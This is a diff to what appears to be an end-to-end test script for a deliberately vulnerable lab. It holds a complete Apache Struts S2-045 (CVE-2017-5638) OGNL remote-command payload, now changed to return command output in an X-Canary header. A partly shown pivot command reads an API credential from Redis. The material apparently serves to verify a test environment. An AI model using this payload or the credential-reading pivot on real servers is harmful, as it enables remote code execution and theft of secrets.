@@ -125,7 +125,7 @@ pivot = r'''cred=$(redis-cli -h {cache_ip} -p 6379 GET records:api:credential 2>
 
 # Known S2-045 (CVE-2017-5638) OGNL payload. Only <PIVOT_CMD> is substituted,
 # URL-encoded for placement in the Content-Type header.
-ognl_template = r'''%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='<PIVOT_CMD>').(#cmd=@java.net.URLDecoder@decode(#cmd,'UTF-8')).(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd','/c',#cmd}:{'/bin/sh','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}'''
+ognl_template = r'''%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='<PIVOT_CMD>').(#cmd=@java.net.URLDecoder@decode(#cmd,'UTF-8')).(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd','/c',#cmd}:{'/bin/sh','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#is=#process.getInputStream()).(#out=@org.apache.commons.io.IOUtils@toString(#is)).(#out=#out.trim()).(#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Canary',#out))}'''
 
 ognl_check = "%{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('vulhub',233*233)}.multipart/form-data"
 rce_content_type = ognl_template.replace("<PIVOT_CMD>", urllib.parse.quote(pivot, safe=""))
@@ -151,12 +151,12 @@ if vulhub != "54289":
     sys.stderr.write("campus-records e2e: OGNL evaluation check failed (vulhub=%r, status=%d)\n" % (vulhub, status))
     sys.exit(1)
 
-status, _, body = post(rce_content_type)
-text = body.decode("utf-8", "replace")
-match = re.search(r"canary\{[^{}\s]+\}", text)
+status, headers, _ = post(rce_content_type)
+canary = headers.get("X-Canary") or ""
+match = re.search(r"canary\{[^{}\s]+\}", canary)
 if match is None:
     sys.stderr.write("campus-records e2e: canary not found in RCE response (status=%d)\n" % status)
-    sys.stderr.write(text[:2000])
+    sys.stderr.write(repr(canary))
     sys.exit(1)
 with open(canary_file, "w", encoding="utf-8") as stream:
     stream.write(match.group(0))
